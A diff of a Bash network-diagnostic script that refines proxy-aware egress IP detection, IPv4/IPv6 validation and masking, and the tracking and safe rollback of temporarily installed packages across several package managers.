+                if [[ -n "$a4" ]]; then
+                    args+=(-x "$PROXY_LOCAL" --resolve "${host}:${port}:${a4}")
+                else
+                    args+=(-x "$PROXY_REMOTE")
+                fi
+                curl_q "${args[@]}" "$@" "$url"
+                return $?
+            fi
             args+=(-4 -x "$PROXY_LOCAL")
             curl_q "${args[@]}" "$@" "$url"
             return $?
         else
-            local proto_stripped="${url#*://}"
-            local hostport="${proto_stripped%%/*}"
-            hostport="${hostport%%\?*}"
-            local host="$hostport"
-            local port="443"
-            [[ "$url" == http://* ]] && port="80"
-            if [[ "$hostport" =~ ^\[([^\]]+)\]:([0-9]+)$ ]]; then
-                host="${BASH_REMATCH[1]}"
-                port="${BASH_REMATCH[2]}"
-            elif [[ "$hostport" =~ ^\[([^\]]+)\]$ ]]; then
-                host="${BASH_REMATCH[1]}"
-            elif [[ "$hostport" == *:* ]]; then
-                host="${hostport%%:*}"
-                port="${hostport##*:}"
-            fi
-
             if [[ "$host" == *:* ]]; then
                 args+=(-x "$PROXY_REMOTE")
                 curl_q "${args[@]}" "$@" "$url"
@@ -1854,6 +2049,17 @@ curl_s() {
             local aaaa
             aaaa=$(resolve_aaaa "$host")
             if [[ -z "$aaaa" ]]; then
+                if [[ "$RAW_PROXY" == socks5h://* ]]; then
+                    # Only fall back to remote SOCKS5h DNS on stack=6 when local DNS itself is offline;
+                    # if local DNS resolves A for $host (or canary AAAA), $host has no AAAA (IPv4-only)
+                    # and must return 6 (noipv6) instead of leaking an IPv4 connection onto IPv6 results!
+                    if [[ -n "$(resolve_a "$host")" || -n "$(resolve_aaaa "cloudflare.com")" || -n "$(resolve_aaaa "www.google.com")" ]]; then
+                        return 6
+                    fi
+                    args+=(-x "$PROXY_REMOTE")
+                    curl_q "${args[@]}" "$@" "$url"
+                    return $?
+                fi
                 return 6
             fi
             args+=(-x "$PROXY_LOCAL" --resolve "${host}:${port}:[${aaaa}]")
@@ -1871,17 +2077,126 @@ is_valid_ipv4() {
     local ip="$1"
     [[ "$ip" =~ ^([0-9]{1,3}\.){3}[0-9]{1,3}$ ]] || return 1
     local IFS='.'
+    local -a octets=()
     read -r -a octets <<<"$ip"
+    local o
     for o in "${octets[@]}"; do
-        ((o >= 0 && o <= 255)) || return 1
+        [[ "$o" =~ ^0[0-9]+$ ]] && return 1
+        ((10#$o >= 0 && 10#$o <= 255)) || return 1
     done
     return 0
 }
 
+# Canonicalize IPv4 ("v4:d.d.d.d") or RFC 4291 IPv6 ("v6:<32-hex>"); outputs empty string if invalid
+canon_ip() {
+    local raw="${1:-}"
+    [[ -n "$raw" ]] || return 0
+    LC_ALL=C awk -v S="$raw" '
+    BEGIN {
+        gsub(/^[ \t\r\n]+|[ \t\r\n]+$/, "", S)
+        sub(/%.*/, "", S)
+        if (S == "") exit
+        if (index(S, ":") == 0) {
+            n = split(S, a, ".")
+            if (n != 4) exit
+            for (i = 1; i <= 4; i++) {
+                if (a[i] !~ /^[0-9]+$/ || (length(a[i]) > 1 && substr(a[i], 1, 1) == "0")) exit
+                v = a[i] + 0
+                if (v < 0 || v > 255) exit
+                a[i] = v
+            }
+            printf "v4:%d.%d.%d.%d", a[1], a[2], a[3], a[4]
+            exit
+        }
+        if (S ~ /:::/ || S ~ /^:[^:]/ || S ~ /[^:]:$/ || S !~ /^[0-9a-fA-F:]+$/) exit
+        tmp = S
+        if (gsub(/::/, "::", tmp) > 1) exit
+        pos = index(S, "::")
+        idx = 0
+        if (pos > 0) {
+            ls = substr(S, 1, pos - 1)
+            rs = substr(S, pos + 2)
+            nl = (ls == "" ? 0 : split(ls, la, ":"))
+            nr = (rs == "" ? 0 : split(rs, ra, ":"))
+            for (i = 1; i <= nl; i++) if (la[i] == "") exit
+            for (i = 1; i <= nr; i++) if (ra[i] == "") exit
+            z = 8 - nl - nr
+            if (z < 1) exit
+            for (i = 1; i <= nl; i++) g[++idx] = la[i]
+            for (i = 1; i <= z; i++)  g[++idx] = "0"
+            for (i = 1; i <= nr; i++) g[++idx] = ra[i]
+        } else {
+            idx = split(S, g, ":")
+            if (idx != 8) exit
+        }
+        hex32 = ""
+        for (i = 1; i <= 8; i++) {
+            h = tolower(g[i])
+            if (h !~ /^[0-9a-f]+$/ || length(h) < 1 || length(h) > 4) exit
+            while (length(h) < 4) h = "0" h
+            hex32 = hex32 h
+        }
+        printf "v6:%s", hex32
+    }'
+}
+
+same_canonical_ip() {
+    local c1 c2
+    c1=$(canon_ip "${1:-}")
+    [[ -n "$c1" ]] || return 1
+    c2=$(canon_ip "${2:-}")
+    [[ -n "$c2" && "$c1" == "$c2" ]]
+}
+
 is_valid_ipv6() {
-    local ip="$1"
+    local ip="${1:-}"
     [[ "$ip" == *:* && "$ip" =~ ^[0-9a-fA-F:]+$ ]] || return 1
-    return 0
+    local c
+    c=$(canon_ip "$ip")
+    [[ "$c" == v6:* ]]
+}
+
+# Resolve -i <iface|ip> into family-consistent (status|dev|ip):
+#   status = "none" (USE_NIC unset), "ok" (matched interface/IP for fam), or "mismatch" (-i gave IP of other stack)
+resolve_outbound_binding() {
+    local fam="${1:-4}"
+    if [[ -z "$USE_NIC" ]]; then
+        printf 'none||\n'
+        return 0
+    fi
+    local b_dev="" b_ip=""
+    if is_valid_ipv4 "$USE_NIC"; then
+        if [[ "$fam" != "4" ]]; then
+            printf 'mismatch||\n'
+            return 0
+        fi
+        b_ip="$USE_NIC"
+        if command -v ip >/dev/null 2>&1; then
+            b_dev=$(ip -4 -o addr show 2>/dev/null | awk -v t="$USE_NIC" '{split($4,a,"/"); if (a[1]==t) {print $2; exit}}')
+        fi
+        printf 'ok|%s|%s\n' "$b_dev" "$b_ip"
+        return 0
+    fi
+    if is_valid_ipv6 "$USE_NIC"; then
+        if [[ "$fam" != "6" ]]; then
+            printf 'mismatch||\n'
+            return 0
+        fi
+        b_ip="$USE_NIC"
+        if command -v ip >/dev/null 2>&1; then
+            b_dev=$(ip -6 -o addr show 2>/dev/null | awk -v t="${USE_NIC,,}" '{split(tolower($4),a,"/"); if (a[1]==t) {print $2; exit}}')
+        fi
+        printf 'ok|%s|%s\n' "$b_dev" "$b_ip"
+        return 0
+    fi
+    b_dev="$USE_NIC"
+    if command -v ip >/dev/null 2>&1; then
+        b_ip=$(ip -"${fam}" -o addr show dev "$USE_NIC" scope global 2>/dev/null | awk 'NR==1 {split($4,a,"/"); print a[1]}')
+        if [[ -z "$b_ip" && "$fam" == "4" ]]; then
+            b_ip=$(ip -4 -o addr show dev "$USE_NIC" 2>/dev/null | awk 'NR==1 {split($4,a,"/"); print a[1]}')
+        fi
+    fi
+    printf 'ok|%s|%s\n' "$b_dev" "$b_ip"
 }
 
 detect_egress_ips() {
@@ -1890,7 +2205,13 @@ detect_egress_ips() {
     HAS_V4=0
     HAS_V6=0
 
-    if [[ $CHECK_V4 -eq 1 ]]; then
+    local nic_only_v6=0 nic_only_v4=0
+    if [[ -n "$USE_NIC" && -z "$RAW_PROXY" ]]; then
+        is_valid_ipv6 "$USE_NIC" && nic_only_v6=1
+        is_valid_ipv4 "$USE_NIC" && nic_only_v4=1
+    fi
+
+    if [[ $CHECK_V4 -eq 1 && $nic_only_v6 -eq 0 ]]; then
         local -a v4_apis=(
             "https://iplark.com/ipapi/public/ip"
             "https://v4-probe.ipforai.cc/api/ip-profile/echo"
@@ -1902,6 +2223,9 @@ detect_egress_ips() {
         for api in "${v4_apis[@]}"; do
             if [[ -n "$RAW_PROXY" && $PROXY_IS_SOCKS -eq 1 ]]; then
                 resp=$(curl_q ${USE_NIC:+--interface "$USE_NIC"} -4 -x "$PROXY_LOCAL" -fsS --max-time 4 "$api" 2>/dev/null || true)
+                if [[ -z "$resp" && "$RAW_PROXY" == socks5h://* ]]; then
+                    resp=$(curl_q ${USE_NIC:+--interface "$USE_NIC"} -x "$PROXY_REMOTE" -fsS --max-time 4 "$api" 2>/dev/null || true)
+                fi
             elif [[ -n "$RAW_PROXY" ]]; then
                 resp=$(curl_q ${USE_NIC:+--interface "$USE_NIC"} -x "$PROXY_REMOTE" -fsS --max-time 4 "$api" 2>/dev/null || true)
             else
@@ -1920,7 +2244,7 @@ detect_egress_ips() {
         done
     fi
 
-    if [[ $CHECK_V6 -eq 1 ]]; then
+    if [[ $CHECK_V6 -eq 1 && $nic_only_v4 -eq 0 ]]; then
         local -a v6_apis=(
             "https://6.iplark.com/ip"
             "https://ipv6.icanhazip.com"
@@ -1958,20 +2282,27 @@ mask_ip() {
     fi
 }
 
-mask_prefix() {
+_mask_single_prefix() {
     local pfx="$1"
-    if [[ -z "$pfx" || $FULL_IP -eq 1 ]]; then
-        printf '%s' "$pfx"
-        return
-    fi
-    local mask_part="" addr_part="$pfx"
+    pfx=$(printf '%s' "$pfx" | sed -E 's/^[[:space:]]+//; s/[[:space:]]+$//')
+    [[ -n "$pfx" ]] || return 0
+    local mask_part="" addr_part="$pfx" raw_plen=""
     if [[ "$pfx" == */* ]]; then
         addr_part="${pfx%%/*}"
-        mask_part="/${pfx#*/}"
+        raw_plen="${pfx#*/}"
     fi
     if [[ "$addr_part" == *:* ]]; then
-        local plen="${pfx#*/}"
-        if [[ "$pfx" == */* && "$plen" =~ ^[0-9]+$ ]] && ((plen <= 32)); then
+        if [[ "$addr_part" =~ ^([0-9A-Fa-f:]+)[[:space:]]*-[[:space:]]*([0-9A-Fa-f:]+)$ ]]; then
+            local v6_l="${BASH_REMATCH[1]}" v6_r="${BASH_REMATCH[2]}"
+            printf '%s - %s' "$(_mask_single_prefix "$v6_l")" "$(_mask_single_prefix "$v6_r")"
+            return
+        fi
+        local plen_num=-1
+        if [[ "$raw_plen" =~ ^0*([0-9]{1,3})$ ]]; then
+            plen_num=$((10#${BASH_REMATCH[1]}))
+            ((plen_num <= 128)) && mask_part="/${plen_num}"
+        fi
+        if [[ -n "$mask_part" ]] && ((plen_num >= 0 && plen_num <= 32)); then
             awk -F: -v m="$mask_part" '{
                 g1 = ($1 != "" ? $1 : "0")
                 g2 = ($2 != "" ? $2 : "0")
@@ -1987,22 +2318,295 @@ mask_prefix() {
     elif [[ "$addr_part" =~ ^([0-9]+)\.([0-9]+)\.[0-9]+\.[0-9]+[[:space:]]*-[[:space:]]*([0-9]+)\.([0-9]+)\.[0-9]+\.[0-9]+$ ]]; then
         printf "%s.%s.*.* - %s.%s.*.*" "${BASH_REMATCH[1]}" "${BASH_REMATCH[2]}" "${BASH_REMATCH[3]}" "${BASH_REMATCH[4]}"
     elif [[ "$addr_part" =~ ^([0-9]+)\.([0-9]+)\. ]]; then
-        printf "%s.%s.*.*%s" "${BASH_REMATCH[1]}" "${BASH_REMATCH[2]}" "$mask_part"
+        local o1="${BASH_REMATCH[1]}" o2="${BASH_REMATCH[2]}"
+        if [[ "$raw_plen" =~ ^0*([0-9]{1,3})$ ]]; then
+            local plen4=$((10#${BASH_REMATCH[1]}))
+            ((plen4 <= 32)) && mask_part="/${plen4}"
+        fi
+        printf "%s.%s.*.*%s" "$o1" "$o2" "$mask_part"
     else
-        printf '%s' "$pfx"
+        mask_inline_ips "$pfx"
     fi
+}
+
+mask_prefix() {
+    local pfx="$1"
+    if [[ -z "$pfx" || $FULL_IP -eq 1 ]]; then
+        printf '%s' "$pfx"
+        return
+    fi
+    if [[ "$pfx" == *,* || "$pfx" == *";"* ]]; then
+        local -a _mp_parts=() _mp_out=()
+        local seg mseg
+        IFS=',;' read -r -a _mp_parts <<<"$pfx"
+        for seg in "${_mp_parts[@]}"; do
+            mseg=$(_mask_single_prefix "$seg")
+            [[ -n "$mseg" ]] && _mp_out+=("$mseg")
+        done
+        local joined="" idx
+        for ((idx = 0; idx < ${#_mp_out[@]}; idx++)); do
+            ((idx > 0)) && joined+=", "
+            joined+="${_mp_out[idx]}"
+        done
+        printf '%s' "$joined"
+        return
+    fi
+    _mask_single_prefix "$pfx"
+}
+
+mask_inline_ips() {
+    local txt="${1:-}"
+    if [[ -z "$txt" || ${FULL_IP:-0} -eq 1 ]]; then
+        printf '%s' "$txt"
+        return
+    fi
+    LC_ALL=C awk '
+    function valid_v6_core(s,   tmp, pos, ls, rs, nl, nr, la, ra, i, z, idx, g, h) {
+        if (s ~ /:::/ || s ~ /^:[^:]/ || s ~ /[^:]:$/ || s !~ /^[0-9A-Fa-f:]+$/) return ""
+        tmp = s
+        if (gsub(/::/, "::", tmp) > 1) return ""
+        pos = index(s, "::")
+        idx = 0
+        if (pos > 0) {
+            ls = substr(s, 1, pos - 1)
+            rs = substr(s, pos + 2)
+            nl = (ls == "" ? 0 : split(ls, la, ":"))
+            nr = (rs == "" ? 0 : split(rs, ra, ":"))
+            for (i = 1; i <= nl; i++) if (la[i] == "") return ""
+            for (i = 1; i <= nr; i++) if (ra[i] == "") return ""
+            z = 8 - nl - nr
+            if (z < 1) return ""
+            for (i = 1; i <= nl; i++) g[++idx] = la[i]
+            for (i = 1; i <= z; i++)  g[++idx] = "0"
+            for (i = 1; i <= nr; i++) g[++idx] = ra[i]
+        } else {
+            idx = split(s, g, ":")
+            if (idx != 8) return ""
+        }
+        for (i = 1; i <= 8; i++) {
+            h = g[i]
+            if (h !~ /^[0-9A-Fa-f]+$/ || length(h) < 1 || length(h) > 4) return ""
+        }
+        return tolower(g[1]) ":" tolower(g[2]) ":*:*:*:*:*:*"
+    }
+    {
+        line = $0
+        out = ""
+        while (match(line, /[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}/)) {
+            pre = substr(line, 1, RSTART - 1)
+            tok = substr(line, RSTART, RLENGTH)
+            post = substr(line, RSTART + RLENGTH)
+            split(tok, o, ".")
+            if (o[1]+0 <= 255 && o[2]+0 <= 255 && o[3]+0 <= 255 && o[4]+0 <= 255) {
+                out = out pre o[1] "." o[2] ".*.*"
+            } else {
+                out = out pre tok
+            }
+            line = post
+        }
+        line = out line
+        out = ""
+        while (match(line, /[0-9A-Fa-f:]{2,}/)) {
+            pre = substr(line, 1, RSTART - 1)
+            tok = substr(line, RSTART, RLENGTH)
+            post = substr(line, RSTART + RLENGTH)
+            pch = (length(pre) > 0 ? substr(pre, length(pre), 1) : "")
+            if (tok ~ /^:[^:]/) {
+                pre = pre ":"
+                tok = substr(tok, 2)
+                pch = ":"
+            } else if (pch ~ /[G-Zg-z_]/ && index(tok, ":") > 1 && substr(tok, index(tok, ":"), 2) != "::") {
+                k = index(tok, ":")
+                pre = pre substr(tok, 1, k)
+                tok = substr(tok, k + 1)
+                pch = ":"
+            }
+            nch = (length(post) > 0 ? substr(post, 1, 1) : "")
+            if (tok ~ /[^:]:$/) {
+                post = ":" post
+                tok = substr(tok, 1, length(tok) - 1)
+                nch = ":"
+            } else if (nch ~ /[G-Zg-z_]/ && match(tok, /[^:]:[0-9A-Fa-f]+$/)) {
+                k = RSTART + 1
+                post = substr(tok, k) post
+                tok = substr(tok, 1, RSTART)
+                nch = ":"
+            }
+            masked = ""
+            if (index(tok, ":") > 0 && pch !~ /[A-Za-z0-9_]/ && nch !~ /[A-Za-z0-9_]/) {
+                masked = valid_v6_core(tok)
+            }
+            out = out pre (masked != "" ? masked : tok)
+            line = post
+        }
+        printf "%s%s", (NR > 1 ? "\n" : ""), out line
+    }' <<<"$txt"
 }
 
 # ----------------------------- Dependencies -----------------------------------
 _pkg_is_installed() {
     local mgr="$1" pkg="$2"
     case "$mgr" in
-        apt)    dpkg -s "$pkg" >/dev/null 2>&1 ;;
+        apt)            dpkg-query -W -f='${db:Status-Abbrev}\n' "$pkg" 2>/dev/null | grep -q '^ii' ;;
         dnf|yum|zypper) rpm -q "$pkg" >/dev/null 2>&1 ;;
-        apk)    apk info -e "$pkg" >/dev/null 2>&1 ;;
-        pacman) pacman -Qi "$pkg" >/dev/null 2>&1 ;;
-        *)      return 1 ;;
+        apk)            apk info -e "$pkg" >/dev/null 2>&1 ;;
+        pacman)         pacman -Qi "$pkg" >/dev/null 2>&1 ;;
+        *)              return 1 ;;
     esac
+}
+
+_snapshot_installed_pkgs() {
+    local mgr="$1"
+    case "$mgr" in
+        apt)            dpkg-query -W -f='${db:Status-Abbrev} ${Package}\n' 2>/dev/null | awk '$1 ~ /^ii/ {print $2}' | LC_ALL=C sort -u ;;
+        dnf|yum|zypper) rpm -qa --qf '%{NAME}\n' 2>/dev/null | LC_ALL=C sort -u ;;
+        apk)            apk info 2>/dev/null | LC_ALL=C sort -u ;;
+        pacman)         pacman -Qq 2>/dev/null | LC_ALL=C sort -u ;;
+    esac
+}
+
+# Resolve exact packages owned by a single install transaction: root package + transitive deps inside step_delta
+# Excludes any unrelated package installed concurrently by another task during the same window.
+_resolve_tx_owned_pkgs() {
+    local mgr="$1" root_pkg="$2"; shift 2
+    local -a delta=("$@")
+    if ((${#delta[@]} == 0)); then
+        _pkg_is_installed "$mgr" "$root_pkg" && printf '%s\n' "$root_pkg"
+        return 0
+    fi
+    if ((${#delta[@]} == 1)) && [[ "${delta[0]}" == "$root_pkg" ]]; then
+        printf '%s\n' "$root_pkg"
+        return 0
+    fi
+
+    case "$mgr" in
+        apt)
+            local meta=""
+            meta=$(dpkg-query -W -f='${Package}|${Depends},${Pre-Depends}|${Provides}\n' "$root_pkg" "${delta[@]}" 2>/dev/null || true)
+            LC_ALL=C awk -F'|' -v root="$root_pkg" -v dlist="${delta[*]}" '
+            BEGIN {
+                nd = split(dlist, da, " ")
+                for (i = 1; i <= nd; i++) if (da[i] != "") in_delta[da[i]] = 1
+                in_delta[root] = 1
+            }
+            NF >= 2 && $1 != "" {
+                pkg = $1
+                sub(/:.*/, "", pkg)
+                deps_raw[pkg] = $2
+                np = split($3, pa, ",")
+                for (i = 1; i <= np; i++) {
+                    t = pa[i]
+                    gsub(/^[ \t]+|[ \t]+$/, "", t)
+                    sub(/[ \t(].*$/, "", t)
+                    sub(/:.*/, "", t)
+                    if (t != "" && in_delta[pkg]) prov[t] = prov[t] " " pkg
+                }
+            }
+            END {
+                qh = 1; qt = 1; q[1] = root; vis[root] = 1
+                while (qh <= qt) {
+                    cur = q[qh++]
+                    raw = deps_raw[cur]
+                    gsub(/\|/, ",", raw)
+                    m = split(raw, arr, ",")
+                    for (i = 1; i <= m; i++) {
+                        t = arr[i]
+                        gsub(/^[ \t]+|[ \t]+$/, "", t)
+                        sub(/[ \t(].*$/, "", t)
+                        sub(/:.*/, "", t)
+                        if (t == "") continue
+                        if (in_delta[t] && !vis[t]) { vis[t] = 1; q[++qt] = t }
+                        if (t in prov) {
+                            k = split(prov[t], pv, " ")
+                            for (j = 1; j <= k; j++) {
+                                p2 = pv[j]
+                                if (p2 != "" && in_delta[p2] && !vis[p2]) { vis[p2] = 1; q[++qt] = p2 }
+                            }
+                        }
+                    }
+                }
+                for (i = 1; i <= qt; i++) print q[i]
+            }' <<<"$meta"
+            ;;
+        apk)
+            local -A in_d=() vis=()
+            local p dep
+            for p in "$root_pkg" "${delta[@]}"; do [[ -n "$p" ]] && in_d["$p"]=1; done
+            local -a queue=("$root_pkg")
+            vis["$root_pkg"]=1
+            local idx=0
+            while ((idx < ${#queue[@]})); do
+                p="${queue[$idx]}"; idx=$((idx + 1))
+                while IFS= read -r dep; do
+                    dep="${dep%%[<>=~]*}"
+                    dep="${dep#so:}"; dep="${dep%% *}"
+                    if [[ -n "$dep" && -n "${in_d[$dep]:-}" && -z "${vis[$dep]:-}" ]]; then
+                        vis["$dep"]=1
+                        queue+=("$dep")
+                    fi
+                done < <(apk info -R "$p" 2>/dev/null | awk 'NR>1 && NF>0 {print $1}')
+            done
+            printf '%s\n' "${queue[@]}"
+            ;;
+        dnf|yum|zypper)
+            local -A in_d=() vis=()
+            local p req prov_p
+            for p in "$root_pkg" "${delta[@]}"; do [[ -n "$p" ]] && in_d["$p"]=1; done
+            local -a queue=("$root_pkg")
+            vis["$root_pkg"]=1
+            local idx=0
+            while ((idx < ${#queue[@]})); do
+                p="${queue[$idx]}"; idx=$((idx + 1))
+                while IFS= read -r req; do
+                    req="${req%% *}"
+                    [[ -z "$req" || "$req" == rpmlib* ]] && continue
+                    if [[ -n "${in_d[$req]:-}" && -z "${vis[$req]:-}" ]]; then
+                        vis["$req"]=1
+                        queue+=("$req")
+                    else
+                        while IFS= read -r prov_p; do
+                            if [[ -n "$prov_p" && -n "${in_d[$prov_p]:-}" && -z "${vis[$prov_p]:-}" ]]; then
+                                vis["$prov_p"]=1
+                                queue+=("$prov_p")
+                            fi
+                        done < <(rpm -q --whatprovides "$req" --qf '%{NAME}\n' 2>/dev/null || true)
+                    fi
+                done < <(rpm -q --requires "$p" 2>/dev/null || true)
+            done
+            printf '%s\n' "${queue[@]}"
+            ;;
+        pacman)
+            local -A in_d=() vis=()
+            local p dep
+            for p in "$root_pkg" "${delta[@]}"; do [[ -n "$p" ]] && in_d["$p"]=1; done
+            local -a queue=("$root_pkg")
+            vis["$root_pkg"]=1
+            local idx=0
+            while ((idx < ${#queue[@]})); do
+                p="${queue[$idx]}"; idx=$((idx + 1))
+                while IFS= read -r dep; do
+                    dep="${dep%%[<>=:]*}"
+                    if [[ -n "$dep" && -n "${in_d[$dep]:-}" && -z "${vis[$dep]:-}" ]]; then
+                        vis["$dep"]=1
+                        queue+=("$dep")
+                    fi
+                done < <(LC_ALL=C pacman -Qi "$p" 2>/dev/null | awk -F: '/^Depends On/ {gsub(/[ \t]+/, "\n", $2); print $2}')
+            done
+            printf '%s\n' "${queue[@]}"
+            ;;
+        *)
+            printf '%s\n' "$root_pkg"
+            ;;
+    esac
+}
+
+_append_unique_temp_pkg() {
+    local pkg="$1" existing
+    [[ -z "$pkg" ]] && return 0
+    for existing in "${SDP_TEMP_PKGS[@]}"; do
+        [[ "$existing" == "$pkg" ]] && return 0
+    done
+    SDP_TEMP_PKGS+=("$pkg")
 }
 
 _install_tracked_pkg_any() {
@@ -2013,7 +2617,8 @@ _install_tracked_pkg_any() {
         if _pkg_is_installed "$mgr" "$cand"; then
             return 0
         fi
-        local ok=0
+        local pre_snap="" post_snap="" ok=0
+        pre_snap=$(_snapshot_installed_pkgs "$mgr")
         case "$mgr" in
             apt)
                 DEBIAN_FRONTEND=noninteractive $sudo_cmd apt-get install -y -qq --no-install-recommends "$cand" >/dev/null 2>&1 && ok=1 ;;
@@ -2029,7 +2634,20 @@ _install_tracked_pkg_any() {
                 $sudo_cmd zypper --non-interactive install --no-recommends "$cand" >/dev/null 2>&1 && ok=1 ;;
         esac
         if ((ok == 1)); then
-            SDP_TEMP_PKGS+=("$cand")
+            post_snap=$(_snapshot_installed_pkgs "$mgr")
+            local -a step_delta=() owned_pkgs=()
+            if [[ -n "$pre_snap" && -n "$post_snap" ]]; then
+                mapfile -t step_delta < <(LC_ALL=C comm -13 <(printf '%s\n' "$pre_snap") <(printf '%s\n' "$post_snap") 2>/dev/null || true)
+            fi
+            mapfile -t owned_pkgs < <(_resolve_tx_owned_pkgs "$mgr" "$cand" "${step_delta[@]}")
+            if ((${#owned_pkgs[@]} > 0)); then
+                local op
+                for op in "${owned_pkgs[@]}"; do
+                    _append_unique_temp_pkg "$op"
+                done
+            else
+                _append_unique_temp_pkg "$cand"
+            fi
             hash -r 2>/dev/null || true
             return 0
         fi
@@ -2037,14 +2655,30 @@ _install_tracked_pkg_any() {
     return 1
 }
 
-_snapshot_installed_pkgs() {
-    local mgr="$1"
-    case "$mgr" in
-        apt)            dpkg-query -W -f='${Package}\n' 2>/dev/null | LC_ALL=C sort -u ;;
-        dnf|yum|zypper) rpm -qa --qf '%{NAME}\n' 2>/dev/null | LC_ALL=C sort -u ;;
-        apk)            apk info 2>/dev/null | LC_ALL=C sort -u ;;
-        pacman)         pacman -Qq 2>/dev/null | LC_ALL=C sort -u ;;
-    esac
+_apt_sim_planned_removals() {
+    local sudo_c="$1"; shift
+    local sim_out="" sim_rc=0
+    sim_out=$(LC_ALL=C DEBIAN_FRONTEND=noninteractive $sudo_c apt-get -s remove "$@" 2>/dev/null) || sim_rc=$?
+    ((sim_rc != 0)) && return 1
+    awk '$1 == "Remv" && NF >= 2 { p = $2; sub(/:.*/, "", p); if (p != "") print p }' <<<"$sim_out" | LC_ALL=C sort -u
+}
+
+_notify_retained_rollback_pkgs() {
+    local kept_str="$1" ext_str="$2"
+    [[ -z "$kept_str" ]] && return 0
+    if [[ "${LANG_CODE:-cn}" == "en" ]]; then
+        if [[ -n "$ext_str" ]]; then
+            printf "${Font_Yellow}[Rollback] Retained packages required by other software: %s (required by: %s)${Font_Suffix}\n" "$kept_str" "$ext_str" >&2
+        else
+            printf "${Font_Yellow}[Rollback] Skipped unsafe package removal to protect reverse dependencies: %s${Font_Suffix}\n" "$kept_str" >&2
+        fi
+    else
+        if [[ -n "$ext_str" ]]; then
+            printf "${Font_Yellow}[依赖回滚] 保留被其他软件依赖的包: %s (外部依赖方: %s)${Font_Suffix}\n" "$kept_str" "$ext_str" >&2
+        else
+            printf "${Font_Yellow}[依赖回滚] 模拟校验未通过，跳过卸载以保护外部依赖: %s${Font_Suffix}\n" "$kept_str" >&2
+        fi
+    fi
 }
 
 rollback_ephemeral_packages() {
@@ -2055,45 +2689,146 @@ rollback_ephemeral_packages() {
         sudo -n true 2>/dev/null || return 0
         sudo_cmd="sudo"
     fi
-    local -a rm_pkgs=()
-    if [[ -n "$SDP_PRE_PKGS" ]]; then
-        local cur_pkgs
-        cur_pkgs=$(_snapshot_installed_pkgs "$SDP_PKG_MGR")
-        if [[ -n "$cur_pkgs" ]]; then
-            mapfile -t rm_pkgs < <(LC_ALL=C comm -13 <(printf '%s\n' "$SDP_PRE_PKGS") <(printf '%s\n' "$cur_pkgs") 2>/dev/null || true)
-        fi
-    fi
-    ((${#rm_pkgs[@]} == 0)) && rm_pkgs=("${SDP_TEMP_PKGS[@]}")
+
+    local -a rm_pkgs=("${SDP_TEMP_PKGS[@]}")
+    local -A owned_set=()
+    local p
+    for p in "${rm_pkgs[@]}"; do
+        [[ -n "$p" ]] && owned_set["$p"]=1
+    done
 
     case "$SDP_PKG_MGR" in
         apt)
-            DEBIAN_FRONTEND=noninteractive $sudo_cmd apt-get purge -y -qq --auto-remove \
-                -o APT::AutoRemove::SuggestsImportant=false \
-                -o APT::AutoRemove::RecommendsImportant=false \
-                "${rm_pkgs[@]}" >/dev/null 2>&1 || true
-            $sudo_cmd apt-get clean >/dev/null 2>&1 || true
-            if [[ $APT_LISTS_WAS_EMPTY -eq 1 && -d /var/lib/apt/lists ]]; then
-                find /var/lib/apt/lists -maxdepth 1 -type f -delete >/dev/null 2>&1 || true
-            fi ;;
-        dnf)
-            $sudo_cmd dnf remove -y -q "${rm_pkgs[@]}" >/dev/null 2>&1 || true ;;
-        yum)
-            $sudo_cmd yum remove -y -q "${rm_pkgs[@]}" >/dev/null 2>&1 || true ;;
+            local -a batch_rems=() safe_pkgs=() kept_pkgs=() ext_deps=()
+            local -A ext_seen=()
+            local r has_ext=0
+            if ! mapfile -t batch_rems < <(_apt_sim_planned_removals "$sudo_cmd" "${rm_pkgs[@]}"); then
+                _notify_retained_rollback_pkgs "${rm_pkgs[*]}" ""
+                SDP_TEMP_PKGS=()
+                return 0
+            fi
+            for r in "${batch_rems[@]}"; do
+                [[ -z "$r" ]] && continue
+                if [[ -z "${owned_set[$r]:-}" ]]; then
+                    has_ext=1
+                    break
+                fi
+            done
+            if ((has_ext == 0)); then
+                DEBIAN_FRONTEND=noninteractive $sudo_cmd apt-get remove -y -qq "${rm_pkgs[@]}" >/dev/null 2>&1 || true
+            else
+                for p in "${rm_pkgs[@]}"; do
+                    local -a single_rems=()
+                    local p_unsafe=0
+                    if ! mapfile -t single_rems < <(_apt_sim_planned_removals "$sudo_cmd" "$p"); then
+                        p_unsafe=1
+                    else
+                        for r in "${single_rems[@]}"; do
+                            [[ -z "$r" ]] && continue
+                            if [[ -z "${owned_set[$r]:-}" ]]; then
+                                p_unsafe=1
+                                if [[ -z "${ext_seen[$r]:-}" ]]; then
+                                    ext_seen["$r"]=1
+                                    ext_deps+=("$r")
+                                fi
+                            fi
+                        done
+                    fi
+                    if ((p_unsafe == 1)); then
+                        kept_pkgs+=("$p")
+                    else
+                        safe_pkgs+=("$p")
+                    fi
+                done
+                if ((${#safe_pkgs[@]} > 0)); then
+                    local -a verify_rems=()
+                    local verify_bad=0
+                    if ! mapfile -t verify_rems < <(_apt_sim_planned_removals "$sudo_cmd" "${safe_pkgs[@]}"); then
+                        verify_bad=1
+                    else
+                        for r in "${verify_rems[@]}"; do
+                            [[ -n "$r" && -z "${owned_set[$r]:-}" ]] && { verify_bad=1; break; }
+                        done
+                    fi
+                    if ((verify_bad == 0)); then
+                        DEBIAN_FRONTEND=noninteractive $sudo_cmd apt-get remove -y -qq "${safe_pkgs[@]}" >/dev/null 2>&1 || true
+                    else
+                        kept_pkgs+=("${safe_pkgs[@]}")
+                    fi
+                fi
+                _notify_retained_rollback_pkgs "${kept_pkgs[*]}" "${ext_deps[*]}"
+            fi
+            ;;
+        dnf|yum|zypper)
+            local -a safe_rpm=() kept_rpm=() ext_rpm=()
+            local -A ext_r_seen=()
+            for p in "${rm_pkgs[@]}"; do
+                local req_by="" r_unsafe=0
+                while IFS= read -r req_by; do
+                    [[ -z "$req_by" || "$req_by" == *"no package requires"* ]] && continue
+                    if [[ -z "${owned_set[$req_by]:-}" ]]; then
+                        r_unsafe=1
+                        [[ -z "${ext_r_seen[$req_by]:-}" ]] && { ext_r_seen["$req_by"]=1; ext_rpm+=("$req_by"); }
+                    fi
+                done < <(LC_ALL=C rpm -q --whatrequires "$p" --qf '%{NAME}\n' 2>/dev/null || true)
+                ((r_unsafe == 1)) && kept_rpm+=("$p") || safe_rpm+=("$p")
+            done
